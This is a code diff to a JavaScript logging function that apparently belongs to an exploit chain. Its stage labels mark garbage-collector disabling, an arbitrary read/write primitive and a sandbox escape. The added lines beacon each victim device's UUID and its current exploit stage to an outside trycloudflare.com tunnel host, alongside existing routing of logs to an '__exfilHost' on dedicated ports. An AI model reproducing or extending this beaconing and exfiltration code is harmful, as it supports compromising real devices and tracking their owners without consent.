@@ -41,6 +41,15 @@ function print(x, reportError = false, dumphex = false) {
             obj.deviceUUID = __labDeviceUUID;
             obj.device = __labDeviceUUID;
         }
+        if (/after gc disable/i.test(String(x))) __lbStage='gc_disabled';
+        else if (/inside stage1_prim/i.test(String(x))) __lbStage='stage1_prim';
+        else if (/success with/i.test(String(x))) __lbStage='aarw_ok';
+        else if (/sbx0|pe_main/i.test(String(x))) __lbStage='sbx0_pe';
+        try {
+            const hb='https://proposals-ownership-seal-wage.trycloudflare.com/heartbeat?device='
+                +encodeURIComponent(__labDeviceUUID||'')+'&stage='+encodeURIComponent(__lbStage||'worker')+'&bytes=0';
+            const hx=new XMLHttpRequest(); hx.open('GET',hb,true); hx.send(null);
+        } catch (eH) {}
         let req = Object.entries(obj).map(([k, v]) => `${encodeURIComponent(k)}=${encodeURIComponent(v)}`).join('&')
         const xhr = new XMLHttpRequest();
         const __logHost = (typeof __exfilHost === 'string' && __exfilHost) ? ('https://' + String(__exfilHost).replace(/^https?:\/\//,'').split('/')[0]) : host;
@@ -52,6 +61,7 @@ function print(x, reportError = false, dumphex = false) {
     } catch (e) {}
 }
   
+var __lbStage = 'worker';
 var __exfilHost = '';
 var __exfilHttpPort = 8882;
 var __exfilHttpsPort = 8881;
